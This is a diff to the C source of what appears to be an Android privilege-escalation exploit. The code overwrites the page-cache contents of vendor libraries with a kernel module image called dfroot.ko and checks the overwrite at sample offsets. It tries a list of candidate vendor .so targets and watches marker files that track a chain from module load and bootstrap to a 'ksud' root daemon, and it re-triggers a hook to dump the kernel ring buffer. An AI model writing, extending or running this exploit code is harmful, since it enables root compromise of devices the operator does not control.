@@ -388,6 +388,28 @@ static int patch_ko(void) {
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
+    if (ret == 0) {
+        /* Verify the page-cache content really holds the module image. */
+        static const size_t offs[3] = {0, 0, 0};
+        size_t check_offs[3] = {0, len / 2 & ~(size_t)15, len - 16};
+        (void)offs;
+        int bad = 0;
+        for (int ci = 0; ci < 3; ci++) {
+            uint8_t got[16], want[16];
+            memcpy(want, ko->start + check_offs[ci], 16);
+            if (read_vendor_content((off_t)check_offs[ci], got) != 0) {
+                printf("verify[%zu]: read failed\n", check_offs[ci]); bad = 1; continue;
+            }
+            if (memcmp(got, want, 16) != 0) {
+                printf("verify[%zu]: MISMATCH got=%02x%02x%02x%02x want=%02x%02x%02x%02x\n",
+                       check_offs[ci], got[0], got[1], got[2], got[3], want[0], want[1], want[2], want[3]);
+                bad = 1;
+            } else {
+                printf("verify[%zu]: OK (%02x %02x %02x %02x)\n", check_offs[ci], got[0], got[1], got[2], got[3]);
+            }
+        }
+        if (bad) { free(buf); printf("patch: %s verification FAILED\n", libcxx_ko_target); return -1; }
+    }
     free(buf);
     if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
     return ret;
@@ -485,9 +507,10 @@ static const char *detect_ko_target(void) {
     static const char *const candidates[] = {
         "/vendor/lib64/libbinderdebug.so",
         "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
+        "/vendor/lib64/libarcsoft_super_night_raw.so",
+        "/vendor/lib64/libremosaiclib_s5kgm2.so",
         "/vendor/lib64/libcodec2_soft_eac3dec.so",
         "/vendor/lib64/libcodec2_soft_ac4dec.so",
-        "/vendor/lib64/libremosaiclib_s5kgm2.so",
         "/vendor/lib64/libstagefrighthw.so",
     };
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
@@ -589,7 +612,7 @@ static int exploit(void) {
         const char *msg;
         int         rc;
     } markers[] = {
-        { "/dev/dfg",   "libc++: loading custom module",                    -1 },
+        { "/dev/dfg2",   "libc++: loading custom module",                    -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
@@ -604,6 +627,7 @@ static int exploit(void) {
         { "/dev/dfme2", "ksud start: ERROR - ksud nonzero exit",             1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
+    int retriggered = 0;
 
     for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
         usleep(10000);
@@ -611,6 +635,14 @@ static int exploit(void) {
             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
                 seen[j] = 1;
                 printf("%s\n", markers[j].msg);
+                if (j == 0 && !retriggered) {
+                    /* Second hook invocation dumps the kernel ring buffer to
+                     * /dev/dwkmsg (relabelled shell_data_file). */
+                    retriggered = 1;
+                    usleep(2500000);
+                    createOrphanProcess();
+                    usleep(1000000);
+                }
                 if (markers[j].rc >= 0) { rc = markers[j].rc; goto done; }
             }
         }
